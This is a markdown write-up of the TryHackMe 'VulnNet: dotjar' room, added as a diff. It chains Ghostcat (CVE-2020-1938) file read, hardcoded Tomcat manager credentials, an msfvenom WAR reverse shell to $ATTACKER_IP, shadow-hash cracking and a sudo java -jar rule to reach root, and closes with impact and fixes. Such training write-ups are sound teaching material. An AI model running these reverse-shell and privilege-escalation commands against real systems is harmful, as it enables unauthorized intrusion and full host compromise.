@@ -1,0 +1,147 @@
+---
+title: 'VulnNet: dotjar'
+description: "Tomcat's exposed AJP port is exploited with Ghostcat (CVE-2020-1938) to read web.xml and leak manager credentials; a WAR reverse shell gives a foothold, a world-readable shadow backup cracks to an SSH user, and sudo java -jar any jar yields a SUID-bash root."
+date: 2026-03-01
+platform: tryhackme
+room: 'VulnNet: dotjar'
+roomUrl: 'https://tryhackme.com/room/vulnnetdotjar'
+difficulty: medium
+tags:
+  - 'web'
+  - 'cve'
+  - 'rce'
+  - 'password-cracking'
+  - 'sudo'
+  - 'linux'
+  - 'privesc'
+vulnClasses:
+  - 'arbitrary file read'
+  - 'hardcoded credentials'
+  - 'authenticated remote code execution'
+  - 'weak credentials'
+  - 'insecure sudo configuration'
+translation: done
+draft: false
+---
+
+_A walkthrough of the "VulnNet: dotjar" room from TryHackMe. An Apache Tomcat with an exposed AJP connector falls to Ghostcat (CVE-2020-1938): reading_ _`web.xml`_ _leaks the manager credentials, a WAR reverse shell gets us a shell, a world-readable shadow backup cracks to an SSH user, and a_ _`sudo java -jar _.jar`\* _rule lets us run our own jar to SUID bash and root._
+
+> VulnNet: dotjar is an authorized training challenge on TryHackMe; everything here was performed against a legal practice target. Both flags and every recovered credential are shown as `THM{<redacted>}` / `<redacted>` — real on the box, withheld here.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Apache **Tomcat 9.0.30** with the **AJP** connector on 8009 → **Ghostcat (CVE-2020-1938)** reads `/WEB-INF/web.xml`, which embeds the **`webdev`** **manager credentials** → authenticate to `/manager/text` and **deploy a WAR reverse shell** → shell as `web` → `linpeas` finds a world-readable `/var/backups/shadow-backup-alt.gz` → crack `jdk-admin`'s SHA-512 hash (`hashcat -m 1800` + rockyou) → SSH as **jdk-admin** (user flag) → `sudo -l` allows `/usr/bin/java -jar *.jar` as root → compile a jar that runs `chmod +s /bin/bash` → `/bin/bash -p` for **root**.
+
+</Callout>
+
+### **The target**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+`nmap` shows SSH, the Tomcat AJP connector, and the Tomcat HTTP port:
+
+```text
+22/tcp   open  ssh    OpenSSH 8.2p1 Ubuntu
+8009/tcp open  ajp13  Apache Jserv (Protocol v1.3)
+8080/tcp open  http   Apache Tomcat 9.0.30
+```
+
+Tomcat 9.0.30 with an exposed AJP (8009) connector is the textbook **Ghostcat** setup.
+
+### **The vulnerability**
+
+Ghostcat (CVE-2020-1938) abuses the AJP protocol's trust to read — and in some configs include — files inside the web application. Here it reads `WEB-INF/web.xml`, which a developer stuffed with the Tomcat manager credentials. From there it's a standard authenticated Tomcat manager RCE.
+
+<Callout type="insight">
+
+The chain hinges on two bad habits layered on the CVE: **AJP exposed to the network** (Ghostcat lets anyone read `web.xml`), and **credentials hardcoded in** **`web.xml`**. Ghostcat on its own is “only” file read — but when the file you can read contains the manager password, file read becomes code execution via a WAR deploy.
+
+</Callout>
+
+### **Step 1 — Ghostcat reads web.xml → leak manager creds**
+
+```text
+msf > use auxiliary/admin/http/tomcat_ghostcat
+msf > set RHOSTS $IP    # RPORT 8009, FILENAME /WEB-INF/web.xml
+msf > run
+# <web-app> ... developer access: webdev:<redacted> ...
+```
+
+### **Step 2 — Tomcat manager WAR deploy → reverse shell (web)**
+
+The GUI manager is blocked, but the text interface accepts the leaked credentials. Build a WAR reverse shell, deploy it, and trigger it:
+
+```text
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=$ATTACKER_IP LPORT=4444 -f war -o revshell.war
+curl --upload-file revshell.war -H "Authorization: Basic <redacted>" \
+  "http://$IP:8080/manager/text/deploy?path=/revshell1"
+nc -lvnp 4444
+curl http://$IP:8080/revshell1/<jsp-name>.jsp   # -> shell as web
+```
+
+### **Step 3 — shadow backup → crack → SSH as jdk-admin (user flag)**
+
+`linpeas` flags a world-readable shadow backup. Unzip it and crack a user hash:
+
+```text
+gunzip -c /var/backups/shadow-backup-alt.gz   # root/jdk-admin/web SHA-512 hashes
+hashcat -m 1800 -a 0 jdk_admin_hash.txt rockyou.txt   # jdk-admin : <redacted>
+ssh jdk-admin@$IP
+jdk-admin@...:~$ cat user.txt   # THM{<redacted>}
+```
+
+### **Step 4 — sudo java -jar → SUID bash → root**
+
+```text
+jdk-admin@...:~$ sudo -l
+# (root) /usr/bin/java -jar *.jar
+```
+
+We can run _any_ jar as root. Compile one that SUIDs bash, then drop to a root shell:
+
+```text
+// Main.java
+Process process = Runtime.getRuntime().exec("chmod +s /bin/bash");
+```
+
+```text
+javac Main.java && jar cfe Main.jar Main Main.class
+sudo /usr/bin/java -jar Main.jar      # Success! -> /bin/bash is now SUID root
+/bin/bash -p                          # whoami -> root
+# cat /root/root.txt -> THM{<redacted>}
+```
+
+### **Impact**
+
+<Callout type="critical">
+
+**Critical — CVSS 3.1 \~9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). An unauthenticated attacker reads arbitrary webapp files via Ghostcat (CVE-2020-1938), recovers hardcoded Tomcat manager credentials, and deploys a WAR for remote code execution. A world-readable shadow backup and a weak password escalate to an interactive user, and an unrestricted `sudo java -jar *.jar` rule gives full root — complete host compromise.
+
+</Callout>
+
+### **Recommended fix**
+
+<Callout type="fix">
+
+- **Patch Tomcat** (9.0.31+) and **disable or firewall the AJP connector** if unused; set a `requiredSecret` on AJP.
+- **Never hardcode credentials in** **`web.xml`**; use a secrets manager and rotate the exposed password.
+- **Don't leave shadow backups world-readable.** Restrict `/var/backups` and store backups encrypted.
+- **Fix the sudo rule.** `java -jar *.jar` as root is equivalent to a root shell; scope sudo to a specific, trusted jar with an absolute path, or remove it.
+
+</Callout>
+
+### **Takeaways**
+
+- **Exposed AJP = Ghostcat.** Tomcat 9.0.30 with 8009 open is an instant file-read primitive.
+- **File read + secrets in config = RCE.** The leaked `web.xml` password turned Ghostcat into a manager WAR deploy.
+- **World-readable backups are a gift.** A shadow backup is a straight path to cracked logins.
+- **`sudo ... *.jar`** **is root.** Any wildcard that lets you supply the executed code is a privilege escalation.
+
+VulnNet: dotjar is a clean CVE-to-root chain where each misconfiguration amplifies the last. Thanks for reading.
